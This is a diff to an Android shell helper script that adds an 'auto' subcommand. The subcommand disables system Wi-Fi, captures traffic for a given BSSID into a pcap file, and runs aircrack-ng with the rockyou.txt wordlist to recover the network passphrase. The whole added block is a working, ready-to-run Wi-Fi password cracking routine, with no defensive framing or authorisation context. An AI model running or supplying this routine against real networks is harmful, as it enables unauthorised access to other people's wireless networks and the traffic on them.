@@ -76,6 +76,17 @@ case "$1" in
   sys)
     id; cat /proc/self/status 2>/dev/null | grep -E 'CapEff|CapBnd'; cat /proc/self/attr/current
     ;;
+  auto)
+    BSSID="$2"; CH="$3"; SECS="${4:-60}"; OUT="${5:-$W/capauto.pcap}"
+    /system/bin/cmd wifi set-wifi-enabled disabled >/dev/null 2>&1
+    sleep 3
+    /system/bin/ip link set wlan0 up >/dev/null 2>&1
+    $BIN sdump "$SECS" "$OUT" 2>&1 | tail -2
+    /system/bin/cmd wifi set-wifi-enabled enabled >/dev/null 2>&1
+    ls -la "$OUT"
+    echo "--- crack ---"
+    timeout 900 /system/bin/aircrack-ng -w "$W/rockyou.txt" -b "$BSSID" "$OUT" 2>&1 | tr '\r' '\n' | grep -aE "KEY FOUND|Passphrase not|handshake|No valid|keys tested" | tail -5
+    ;;
   fwm)
     V="$2"
     echo "arg='$V'"
